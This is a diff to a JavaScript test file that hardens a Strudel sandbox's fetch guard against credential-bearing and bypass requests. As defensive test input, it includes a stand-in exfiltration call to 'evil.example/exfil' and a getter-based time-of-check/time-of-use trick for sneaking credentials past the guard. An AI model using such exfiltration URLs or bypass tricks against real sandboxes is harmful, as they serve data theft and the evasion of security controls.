@@ -7731,8 +7731,9 @@ test("lockSandboxBuiltins seals cross-origin parent/top/location functions, wrap
     assert.equal(isAllowedStrudelFetchUrl("https://felixroos.github.io/webaudiofontdata/sound/piano.js?leak=1", soundMap, baseHref), false);
 
     let fetchCalls = 0;
+    const seenInits = [];
     const fetchTarget = {
-      fetch: async (url) => { fetchCalls++; return { ok: true, url: String(url) }; },
+      fetch: async (url, init) => { fetchCalls++; seenInits.push(init); return { ok: true, url: String(url) }; },
     };
     installStrudelFetchGuard({ target: fetchTarget, getSoundMap: () => soundMap, baseHref });
     await fetchTarget.fetch("https://cdn.example.com/kit/bd%231.wav");
@@ -7740,7 +7741,22 @@ test("lockSandboxBuiltins seals cross-origin parent/top/location functions, wrap
     await assert.rejects(() => fetchTarget.fetch("https://evil.example/exfil?s=1"), /Direct fetch\\(\\) is disabled/);
     await assert.rejects(() => fetchTarget.fetch("https://cdn.example.com/kit/bd%231.wav", { method: "POST" }), /Direct fetch\\(\\) is disabled/);
     await assert.rejects(() => fetchTarget.fetch("https://cdn.example.com/kit/bd%231.wav", { body: "x" }), /Direct fetch\\(\\) is disabled/);
+    await assert.rejects(() => fetchTarget.fetch("https://cdn.example.com/kit/bd%231.wav", { credentials: "include" }), /Direct fetch\\(\\) is disabled/);
+    await assert.rejects(() => fetchTarget.fetch(new Request("https://cdn.example.com/kit/bd%231.wav", { credentials: "include" })), /Direct fetch\\(\\) is disabled/);
     assert.equal(fetchCalls, 1);
+
+    // Getter-TOCTOU on init.credentials must not reach native fetch with "include".
+    let credReads = 0;
+    const toctouInit = { get credentials() { return credReads++ === 0 ? "omit" : "include"; } };
+    await fetchTarget.fetch("https://cdn.example.com/kit/bd%231.wav", toctouInit);
+    assert.equal(credReads, 1);
+    assert.equal(seenInits[1]?.credentials, "omit");
+
+    // installStrudelFetchGuard must throw fail-closed when fetch is missing or non-configurable.
+    const lockedTarget = {};
+    Object.defineProperty(lockedTarget, "fetch", { value: async () => ({ ok: true }), configurable: false, writable: false });
+    assert.throws(() => installStrudelFetchGuard({ target: lockedTarget, getSoundMap: () => soundMap, baseHref }), /non-configurable/);
+    assert.throws(() => installStrudelFetchGuard({ target: {}, getSoundMap: () => soundMap, baseHref }), /missing or non-configurable/);
 
     // 4. Static check: strudel/main.ts unconditionally blocks XMLHttpRequest and installs fetch guard in desktop mode.
     const strudelSrc = readFileSync("./strudel/main.ts", "utf8");
